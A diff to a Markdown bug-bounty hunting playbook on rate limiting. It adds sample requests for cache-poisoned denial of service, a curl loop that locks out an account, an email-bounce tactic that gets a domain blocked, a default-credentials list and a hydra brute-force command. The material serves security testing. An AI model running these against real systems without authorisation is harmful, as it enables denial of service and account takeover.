@@ -1,7 +1,7 @@
 ---
 name: hunt-brute-force
 description: Hunt Missing/Weak Rate Limiting — login brute force, OTP/2FA brute force (10^6), credential stuffing, username/email enumeration via error differences or timing, weak password policy, missing CAPTCHA, IP-based rate limit bypass via X-Forwarded-For, ReDoS. Medium to Critical depending on target.
-sources: hackerone_public
+sources: hackerone_public, github
 ---
 
 # HUNT-BRUTE-FORCE — Rate Limiting / Brute Force / Enumeration
@@ -109,6 +109,101 @@ for i in $(seq 1 5); do
 done
 # Look for: sequential patterns, short length (<32 chars), predictable format
 ```
+
+### Phase 6a — Application-Level DoS Patterns
+
+**Cookie Bomb:** Check if the server reflects input into cookies without size limits.
+```
+https://target.com/index.php?param1=xxxxxxxxxxxxxx
+```
+If a cookie is set with the long value, the server may be vulnerable to cookie-based DoS.
+
+**Long String DoS:** Profile fields (username, address, profile picture name) accepted without length limits can cause search crashes or 500 errors when looked up by other users.
+
+**Pixel/Frame Flood (Image DoS):** Upload images with extremely large dimensions or GIFs with excessive frames. Also check image-resize params:
+```
+https://target.com/img/vulnerable.jpg?width=99999999999&height=99999999999
+```
+
+**Accept-Encoding Manipulation:**
+```
+Accept-Encoding: gzip, gzip, deflate, br, br
+```
+Duplicate encoding values can trigger excessive resource consumption.
+
+**CPDoS (Cache Poisoned DoS):** Exploit differences between cache-server and origin-server parsing.
+- **HHO (HTTP Header Oversize):** Send a header too large for the origin but within cache limits → origin returns 400, cache serves the error to all users.
+```
+GET /index.html HTTP/1.1
+Host: victim.com
+X-Oversized-Header-1: <very large value>
+```
+- **HMC (HTTP Meta Character):** Inject meta characters (CR/LF/bell) into request headers that the cache accepts but the origin rejects → 400 cached.
+```
+GET /index.html HTTP /1.1
+Host: victim.com
+X-Meta-Malicious-Header: \r\n
+```
+- **HMO (HTTP Method Override):** Use X-HTTP-Method-Override to send a method the cache allows but the origin rejects → 404 cached.
+```
+GET /index.php HTTP/1.1
+Host: victim.com
+X-HTTP-Method-Override: POST
+```
+- **X-Forwarded-Port / X-Forwarded-Host:** Inject non-standard port/host values that the cache processes but the origin rejects → cached error page.
+
+**Email Bounce DoS:** If the app has invite functionality, send invites to invalid email addresses to trigger hard bounces. Exceed the email provider's hard bounce limit (HubSpot: 5%, AWS SES: 2-5%) → email provider blocks the entire domain, all outbound emails fail.
+
+**Permanent Account Lockout:** Repeated failed login attempts can permanently lock a victim's account. Test with:
+```bash
+for i in $(seq 1 20); do
+  curl -s -X POST https://$TARGET/api/login \
+    -d "email=victim@target.com&password=wrong$i"
+done
+```
+If the account gets permanently blocked (not temporary), it's a P2. Ensure no CAPTCHA on login and that old sessions expire after blocking.
+
+### Phase 6b — Weak Password Policy
+
+Check password policies on registration, password reset, and password change:
+- Can you use a password same as email address?
+- Can you use the username as password?
+- Can you use weak passwords (123456, 111111, abcabc, qwerty123)?
+- Is there a maximum password length (causes long password DoS)?
+- Password reset and change pages often have weaker policies than registration.
+
+### Phase 6c — Default Credentials
+
+Test common default credentials on admin panels, dashboards, and service interfaces:
+```bash
+# Common defaults to test
+admin:admin
+admin:password
+admin:123456
+admin:admin123
+root:root
+root:admin
+root:toor
+administrator:administrator
+administrator:password
+user:user
+guest:guest
+test:test
+demo:demo
+
+# Automation
+hydra -L users.txt -P defaults.txt $TARGET http-post-form "/login:user=^USER^&pass=^PASS^:Invalid"
+```
+
+Common services with known defaults:
+- Jenkins: admin/admin (or X-Jenkins header version lookup)
+- Grafana: admin/admin
+- Confluence/Jira: admin/admin
+- MongoDB: no auth by default
+- Redis: no auth by default
+- Elasticsearch: no auth by default
+- Kubernetes dashboard: token or kubeconfig
+- AWS/Azure/GCP metadata: no auth on instance metadata endpoints
 
 ### Phase 6 — ReDoS Detection
 ```bash
